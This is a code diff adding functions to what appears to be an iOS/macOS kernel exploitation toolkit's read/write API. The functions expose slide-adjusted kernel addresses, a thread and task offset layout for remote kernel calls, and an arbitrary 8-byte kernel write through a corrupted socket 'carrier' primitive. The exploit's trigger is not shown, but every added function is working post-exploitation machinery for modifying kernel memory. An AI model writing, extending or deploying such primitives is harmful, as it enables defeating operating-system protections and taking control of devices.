@@ -3,6 +3,75 @@
 
 #pragma mark - Bundled demo operations
 
+int krw_pid_hash_descriptor(uint64_t *address) {
+    NSRecursiveLock *lock = KRWAPILock();
+    [lock lock];
+    @try {
+        KRWContext *context = KRWAPIContext();
+        uint64_t runtime = 0;
+        if (!address) {
+            return KRWAPISetError(KRWStatusInvalidArgument,
+                                  @"missing PID-hash output");
+        }
+        if (!context.primitiveActive ||
+            context->_target.socketPIDHashDescriptor == 0 ||
+            __builtin_add_overflow(
+                context->_target.socketPIDHashDescriptor,
+                context.slide, &runtime)) {
+            return KRWAPISetError(KRWStatusNotReady,
+                @"resolved PID-hash descriptor is unavailable");
+        }
+        *address = runtime;
+        KRWAPIClearError();
+        return KRWStatusOK;
+    } @finally {
+        [lock unlock];
+    }
+}
+
+int krw_remotecall_stack_layout(KRWRemoteCallStackLayout *layout) {
+    NSRecursiveLock *lock = KRWAPILock();
+    [lock lock];
+    @try {
+        KRWContext *context = KRWAPIContext();
+        uint64_t runtime = 0;
+        int32_t spill = context ?
+            (int32_t)context->_target.remoteCallTROSpillFromFP : 0;
+        if (!layout) {
+            return KRWAPISetError(KRWStatusInvalidArgument,
+                                  @"missing RemoteCall layout output");
+        }
+        if (!context.primitiveActive ||
+            context->_target.remoteCallTROLockReturn == 0 || spill == 0 ||
+            context->_target.remoteCallThreadMutexOffset == 0 ||
+            context->_target.remoteCallThreadCtidOffset == 0 ||
+            context->_target.remoteCallThreadIPCActiveOffset == 0 ||
+            context->_target.remoteCallThreadASTOffset == 0 ||
+            context->_target.remoteCallTaskExcGuardOffset == 0 ||
+            context->_target.remoteCallExceptionActionSize == 0 ||
+            __builtin_add_overflow(
+                context->_target.remoteCallTROLockReturn,
+                context.slide, &runtime)) {
+            return KRWAPISetError(KRWStatusNotReady,
+                @"resolved RemoteCall stack layout is unavailable");
+        }
+        *layout = (KRWRemoteCallStackLayout){
+            runtime,
+            spill,
+            context->_target.remoteCallThreadMutexOffset,
+            context->_target.remoteCallThreadCtidOffset,
+            context->_target.remoteCallThreadIPCActiveOffset,
+            context->_target.remoteCallThreadASTOffset,
+            context->_target.remoteCallTaskExcGuardOffset,
+            context->_target.remoteCallExceptionActionSize,
+        };
+        KRWAPIClearError();
+        return KRWStatusOK;
+    } @finally {
+        [lock unlock];
+    }
+}
+
 int krw_kread_bulk_session_begin(void) {
     NSRecursiveLock *lock = KRWAPILock();
     [lock lock];
@@ -95,6 +164,50 @@ int krw_kwrite64_exact(uint64_t address, uint64_t value) {
         }
         KRWAPIClearError();
         return KRWStatusOK;
+    } @finally {
+        [lock unlock];
+    }
+}
+
+int krw_kwrite64_exact_noreadback(uint64_t address, uint64_t value) {
+    NSRecursiveLock *lock = KRWAPILock();
+    [lock lock];
+    @try {
+        KRWContext *context = KRWAPIContext();
+        if (!context.primitiveActive ||
+            ![context isStableSocketCarrierActive]) {
+            return KRWAPISetError(KRWStatusNotReady,
+                @"no-readback write requires the active socket carrier");
+        }
+        if ((address & 7) != 0) {
+            return KRWAPISetError(KRWStatusInvalidArgument,
+                @"no-readback write requires an aligned 8-byte address");
+        }
+        NSError *error = nil;
+        if (![context socketCarrierStoreChunkAtAddress:address
+                                                  input:&value
+                                                   size:sizeof(value)
+                                                  error:&error]) {
+            return KRWAPISetError(KRWStatusPrimitiveFailed,
+                [NSString stringWithFormat:
+                    @"socket no-readback write %@ failed: %@",
+                    KRWHex64(address),
+                    error.localizedDescription ?: context.lastError]);
+        }
+        KRWAPIClearError();
+        return KRWStatusOK;
+    } @finally {
+        [lock unlock];
+    }
+}
+
+BOOL krw_uses_socket_carrier(void) {
+    NSRecursiveLock *lock = KRWAPILock();
+    [lock lock];
+    @try {
+        KRWContext *context = KRWAPIContext();
+        return context.primitiveActive &&
+            [context isStableSocketCarrierActive];
     } @finally {
         [lock unlock];
     }
